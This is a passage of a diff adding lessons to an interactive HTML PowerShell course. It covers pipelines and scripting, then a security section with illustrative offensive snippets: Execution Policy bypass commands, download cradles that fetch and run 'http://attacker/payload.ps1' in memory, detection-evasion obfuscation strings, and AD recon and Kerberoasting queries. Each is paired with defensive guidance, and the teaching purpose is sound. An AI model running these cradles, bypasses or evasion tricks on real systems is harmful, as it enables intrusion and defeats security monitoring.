+ +codeblock(`@(3, 1, 4, 1, 5, 9) | Sort-Object\n@(3, 1, 4, 1, 5, 9) | Sort-Object -Descending | Select-Object -First 3\n@(10, 20, 30) | Measure-Object -Sum`)
+ +`<div class="note"><b>Recon pattern:</b> <code>Get-Process | Sort-Object CPU -Descending | Select-Object -First 5</code> — the five busiest processes. Shape, sort, take — the everyday triage idiom.</div>`,
+ exercise:{prompt:`Sum the array <code>@(10, 20, 30, 40)</code> with <code>Measure-Object -Sum</code> (Count=4; Sum=100).`,starter:`@(10, 20, 30, 40) | `,solution:`@(10, 20, 30, 40) | Measure-Object -Sum`,hint:`<code>Measure-Object -Sum</code>`}},
+
+{id:'cmdlets',part:'Part 2 — The pipeline',module:'Core cmdlets',title:'Get-Process, Get-Content & friends',
+ body:`<p>The <code>Get-*</code> cmdlets are your window into the system. A few core ones (simulated here over a small dataset + virtual files):</p>`
+ +codeblock(`Get-Process | Where-Object { $_.CPU -gt 50 } | ForEach-Object { $_.Name }\n\nGet-Content notes.txt\n\nGet-Content loot.txt | Select-String "pass"`)
+ +`<table class="tbl"><tr><th>Cmdlet</th><th>Does</th></tr>
+ <tr><td><code>Get-Process</code> (gps/ps)</td><td>running processes</td></tr>
+ <tr><td><code>Get-Service</code></td><td>Windows services + status</td></tr>
+ <tr><td><code>Get-ChildItem</code> (ls/dir)</td><td>files &amp; folders</td></tr>
+ <tr><td><code>Get-Content</code> (cat/gc)</td><td>read a file's lines</td></tr>
+ <tr><td><code>Select-String</code> (sls)</td><td>grep-like search</td></tr></table>`,
+ exercise:{prompt:`Read <code>hosts.txt</code> and pipe it to <code>Select-String</code> for <code>"db"</code> (finds <code>db01</code>).`,starter:`Get-Content hosts.txt | `,solution:`Get-Content hosts.txt | Select-String "db"`,hint:`<code>Select-String "db"</code>`}},
+
+/* ===== PART 3 — SCRIPTING ===== */
+{id:'conditionals',part:'Part 3 — Scripting',module:'Control flow',title:'if / elseif / else',
+ body:`<p>Branch on conditions built from the word operators.</p>`
+ +codeblock(`$port = 443\nif ($port -eq 22) { Write-Output "SSH" }\nelseif ($port -eq 443) { Write-Output "HTTPS" }\nelse { Write-Output "other" }`)
+ ,
+ exercise:{prompt:`Set <code>$code = 404</code>. Print <code>not found</code> if it equals 404, else <code>ok</code>.`,starter:`$code = 404\n`,solution:`$code = 404\nif ($code -eq 404) { Write-Output "not found" } else { Write-Output "ok" }`,hint:`<code>if ($code -eq 404) { ... } else { ... }</code>`}},
+
+{id:'loops',part:'Part 3 — Scripting',module:'Control flow',title:'foreach, while & for',
+ body:`<p>Iterate with <code>foreach</code>, <code>while</code>, or a C-style <code>for</code>.</p>`
+ +codeblock(`foreach ($i in @(1, 2, 3)) { Write-Output ($i * $i) }\n\n$n = 1\nwhile ($n -lt 4) { Write-Output "n=$n"; $n += 1 }\n\nfor ($j = 0; $j -lt 3; $j += 1) { Write-Output "j=$j" }`),
+ exercise:{prompt:`Use a <code>foreach</code> over <code>@(2, 4, 6)</code> to print each value doubled (4, 8, 12).`,starter:`foreach ($x in @(2, 4, 6)) { `,solution:`foreach ($x in @(2, 4, 6)) { Write-Output ($x * 2) }`,hint:`<code>Write-Output ($x * 2)</code> inside the loop.`}},
+
+{id:'functions',part:'Part 3 — Scripting',module:'Reuse',title:'Functions',
+ body:`<p>Package reusable logic into functions. Parameters can be named in a <code>param()</code> or positional via <code>$args</code>.</p>`
+ +codeblock(`function Get-Square($n) {\n    Write-Output ($n * $n)\n}\nGet-Square 7\n\nfunction Test-Port($p) {\n    if ($p -eq 443) { Write-Output "open" } else { Write-Output "closed" }\n}\nTest-Port 443`)
+ +`<div class="note"><b>Verb-Noun for your functions too:</b> naming functions <code>Get-Square</code>, <code>Test-Port</code> keeps scripts readable and consistent with built-in cmdlets. Use approved verbs (<code>Get-Verb</code> lists them).</div>`,
+ exercise:{prompt:`Write a function <code>Add-Two($a, $b)</code> that prints their sum. Call <code>Add-Two 20 22</code> → 42.`,starter:`function Add-Two($a, $b) {\n    \n}\n`,solution:`function Add-Two($a, $b) { Write-Output ($a + $b) }\nAdd-Two 20 22`,hint:`<code>Write-Output ($a + $b)</code>`}},
+
+/* ===== PART 4 — POWERSHELL FOR SECURITY ===== */
+{id:'sec-intro',part:'Part 4 — PowerShell security',module:'Why it matters',title:'The attacker\'s favourite shell',
+ body:`<p>PowerShell is built into every modern Windows box, trusted, and extremely capable — which makes it the premier <b>living-off-the-land</b> tool. Attackers rarely drop an EXE when PowerShell can do it in memory, signed by Microsoft.</p>
+ <table class="tbl"><tr><th>Attackers use PowerShell for</th></tr>
+ <tr><td>In-memory execution (no file on disk to scan)</td></tr>
+ <tr><td>Active Directory recon &amp; lateral movement</td></tr>
+ <tr><td>Credential theft and dumping</td></tr>
+ <tr><td>C2 agents (Empire, Covenant, Nishang)</td></tr></table>
+ <div class="note bad"><b>The dual-use reality:</b> the same cmdlets that administer a domain also attack it. That's why defenders can't just block PowerShell — they instrument it (logging, AMSI, Constrained Language Mode). The rest of this section walks both sides.</div>`},
+
+{id:'sec-execpolicy',part:'Part 4 — PowerShell security',module:'Misconceptions',title:'⚠ Execution Policy is not security',
+ body:`<p>Execution Policy (<code>Restricted</code>, <code>RemoteSigned</code>, …) is the single most misunderstood PowerShell "security" feature. It is a <b>safety guard against accidental script runs</b>, not a security boundary — and it's trivially bypassed. <i>(Illustrative.)</i></p>`
+ +staticblock(`# All of these run a script regardless of Execution Policy:\npowershell -ExecutionPolicy Bypass -File evil.ps1\npowershell -ep bypass -c "..."\nGet-Content evil.ps1 | powershell -noprofile -   # pipe into stdin\npowershell -enc <base64>                         # encoded command`,'powershell','illustrative')
+ +`<div class="note bad"><b>Do not rely on Execution Policy to stop attackers.</b> Real controls are <b>Constrained Language Mode</b> (limits what the language can do), application allow-listing (WDAC/AppLocker), AMSI, and script-block logging. Execution Policy only stops a double-clicked <code>.ps1</code> by an unwitting user.</div>`},
+
+{id:'sec-download',part:'Part 4 — PowerShell security',module:'Execution',title:'⚠ Download cradles & in-memory exec',
+ body:`<p>The signature offensive-PowerShell pattern: fetch a script from a server and execute it <b>entirely in memory</b> with <code>Invoke-Expression</code> (<code>IEX</code>) — nothing touches disk, so file-based AV sees nothing. <i>(Illustrative.)</i></p>`
+ +staticblock(`# The classic "download cradle":\nIEX (New-Object Net.WebClient).DownloadString("http://attacker/payload.ps1")\n\n# Modern variants:\nIEX (iwr "http://attacker/p.ps1" -UseBasicParsing)\n$code = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b64)); IEX $code`,'powershell','illustrative')
+ +`<div class="note bad"><b>Detection &amp; defense:</b> <code>IEX</code> + <code>Net.WebClient</code>/<code>DownloadString</code>/<code>FromBase64String</code> are high-signal indicators — script-block logging captures the de-obfuscated command even when it ran in memory. Block/alert on these patterns, enforce Constrained Language Mode, and restrict outbound traffic from workstations.</div>`},
+
+{id:'sec-amsi',part:'Part 4 — PowerShell security',module:'Evasion',title:'⚠ AMSI & obfuscation',
+ body:`<p><b>AMSI</b> (Antimalware Scan Interface) lets Windows Defender scan PowerShell code <i>at runtime</i>, after de-obfuscation, right before execution — a strong defense. So attackers try to blind it. <i>(Illustrative.)</i></p>`
+ +staticblock(`# Obfuscation to dodge static detection (string splitting, case, backticks):\n& ( 'I' + 'E' + 'X' ) ( 'Net.We' + 'bClient' )\niNvOkE-ExPrEsSiOn $p\nI`+"`"+`E`+"`"+`X $p\n\n# AMSI-bypass attempts tamper with the AMSI DLL in memory\n# (patching amsiInitFailed / AmsiScanBuffer) — heavily signatured now.`,'powershell','illustrative')
+ +`<div class="note bad"><b>Arms race:</b> obfuscation defeats naive string matching, but AMSI scans the <i>final</i> buffer, and script-block logging records the real command. Keep AMSI enabled, patch (bypasses get burned fast), and hunt for AMSI-tamper patterns and heavily-obfuscated one-liners rather than exact strings.</div>`},
+
+{id:'sec-recon',part:'Part 4 — PowerShell security',module:'Active Directory',title:'⚠ AD enumeration',
+ body:`<p>Where PowerShell shines offensively is <b>Active Directory</b> — it can query the whole domain with built-in modules. <i>(Illustrative — ties into your AD lab work.)</i></p>`
+ +staticblock(`# Host context\nwhoami /all; hostname; ipconfig /all\n\n# AD recon (ActiveDirectory module / PowerView):\nGet-ADUser -Filter * | Select-Object SamAccountName\nGet-ADComputer -Filter * | Select-Object Name\nGet-ADGroupMember "Domain Admins"\nGet-NetUser; Get-NetGroup; Find-LocalAdminAccess   # PowerView\n\n# Kerberoasting prep: find SPNs\nGet-ADUser -Filter {ServicePrincipalName -ne "$null"}`,'powershell','illustrative')
+ +`<div class="note bad"><b>Blue-team view:</b> bursts of LDAP queries from a workstation, PowerView function names, and <code>Get-AD*</code> from non-admin hosts are hunt signals. Tiered admin, LAPS, and monitoring of directory queries blunt this recon. (This is exactly the enumeration your ECYBER.local lab exercises defend against.)</div>`},
+
+{id:'sec-logging',part:'Part 4 — PowerShell security',module:'Defense & DFIR',title:'Blue team: logging & hardening',
+ body:`<p>Defending PowerShell means <b>instrumenting</b> it, because you can't remove it. The modern Windows logging stack makes even in-memory attacks visible.</p>
+ <table class="tbl"><tr><th>Control</th><th>What it gives you</th></tr>
+ <tr><td><b>Script-block logging</b> (4104)</td><td>the de-obfuscated code that actually ran — gold for DFIR</td></tr>
+ <tr><td><b>Module logging</b> (4103)</td><td>pipeline execution details</td></tr>
+ <tr><td><b>Transcription</b></td><td>full input/output transcripts to a protected share</td></tr>
+ <tr><td><b>AMSI</b></td><td>runtime scanning of the final buffer</td></tr>
+ <tr><td><b>Constrained Language Mode</b></td><td>blocks the risky language features attackers need</td></tr>
+ <tr><td><b>JEA</b> (Just Enough Admin)</td><td>role-limited, logged remote sessions</td></tr></table>
+ <div class="note"><b>Hunt with the data you collect:</b> feed 4104/4103 events into your SIEM (you run Wazuh + Elastic) and alert on <code>IEX</code>+download patterns, encoded commands, AMSI tampering, and PowerView signatures. Prefer <b>PowerShell 7 + logging</b> over trying to ban the shell — visibility beats prohibition.</div>`},
+
+{id:'cheatsheet',ref:true,part:'Reference',module:'Reference',title:'📘 Cheat sheet',
+ body:`<p>One-screen reference. Load any snippet into the Runner.</p>
+ <h2>Basics</h2>
+ <table class="tbl"><tr><th>Syntax</th><th>Meaning</th></tr>
+ <tr><td><code>$x = 5</code></td><td>variable</td></tr>
+ <tr><td><code>"text $x"</code></td><td>interpolation (double quotes)</td></tr>
+ <tr><td><code>@(1,2,3)</code> / <code>@{k=v}</code></td><td>array / hashtable</td></tr>
+ <tr><td><code>-eq -ne -gt -lt -match -like</code></td><td>comparison operators</td></tr>
+ <tr><td><code>Verb-Noun</code></td><td>cmdlet naming</td></tr></table>
+ <h2>Pipeline</h2>
+ <table class="tbl"><tr><th>Cmdlet</th><th>Does</th></tr>
+ <tr><td><code>Where-Object { $_.x -gt 1 }</code> (?)</td><td>filter</td></tr>
+ <tr><td><code>ForEach-Object { $_ }</code> (%)</td><td>transform each</td></tr>
+ <tr><td><code>Select-Object -First N</code></td><td>pick / take</td></tr>
+ <tr><td><code>Sort-Object -Descending</code></td><td>order</td></tr>
+ <tr><td><code>Measure-Object -Sum</code></td><td>count / aggregate</td></tr></table>
+ <h2>Security</h2>
+ <table class="tbl"><tr><th>Concept</th><th>Note</th></tr>
+ <tr><td>Execution Policy</td><td>NOT a security boundary — trivially bypassed</td></tr>
+ <tr><td><code>IEX (New-Object Net.WebClient)...</code></td><td>download cradle, in-memory exec</td></tr>
+ <tr><td>AMSI / script-block logging (4104)</td><td>runtime scan / de-obfuscated record</td></tr>
+ <tr><td>Constrained Language Mode, WDAC</td><td>real controls</td></tr></table>`},
+
+{id:'quiz',part:'Reference',module:'Assessment',title:'🎯 Quiz',
+ body:`<p>Shuffled questions across PowerShell foundations, the pipeline, and Windows/AD security, Easy → Impossible. First-try score is tracked.</p><div id="quizbox"></div>`,
+ onRender:function(){buildQuizSeq();renderQuizStep();}}
+];
+
+/* ---------- boot ---------- */
+loadDone();renderSide();renderQuick();updateProgress();go(0);
+</script>
+</body>
+</html>
